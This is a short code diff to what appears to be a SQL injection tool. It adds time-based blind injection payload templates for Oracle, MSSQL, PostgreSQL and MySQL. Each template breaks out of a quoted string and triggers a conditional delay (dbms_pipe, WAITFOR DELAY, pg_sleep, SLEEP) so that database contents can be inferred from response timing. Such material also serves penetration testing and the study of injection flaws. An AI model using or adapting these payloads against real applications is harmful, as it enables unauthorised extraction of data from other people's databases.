@@ -13,6 +13,7 @@ class Dialect:
     from_dual: str
     error_expr: str
     comment: str
+    time_tmpl: str
 
     def concat(self, *parts: str) -> str:
         it = iter(parts)
@@ -31,6 +32,7 @@ ORACLE = Dialect(
     from_dual=" FROM dual",
     error_expr="TO_CHAR(1/0)",
     comment="--",
+    time_tmpl="'||(SELECT CASE WHEN ({cond}) THEN dbms_pipe.receive_message(('a'),{n}) ELSE NULL END FROM dual)",
 )
 
 MSSQL = Dialect(
@@ -42,6 +44,7 @@ MSSQL = Dialect(
     from_dual="",
     error_expr="CAST(1/0 AS VARCHAR)",
     comment="--",
+    time_tmpl="';IF ({cond}) WAITFOR DELAY '0:0:{n}'",
 )
 
 POSTGRES = Dialect(
@@ -53,6 +56,7 @@ POSTGRES = Dialect(
     from_dual="",
     error_expr="CAST(1/0 AS TEXT)",
     comment="--",
+    time_tmpl="';SELECT CASE WHEN ({cond}) THEN pg_sleep({n}) ELSE pg_sleep(0) END",
 )
 
 MYSQL = Dialect(
@@ -64,6 +68,7 @@ MYSQL = Dialect(
     from_dual="",
     error_expr="(SELECT 1 UNION SELECT 2)",
     comment="-- ",
+    time_tmpl="' AND IF(({cond}),SLEEP({n}),0)",
 )
 
 BY_NAME = {d.name: d for d in (ORACLE, MSSQL, POSTGRES, MYSQL)}
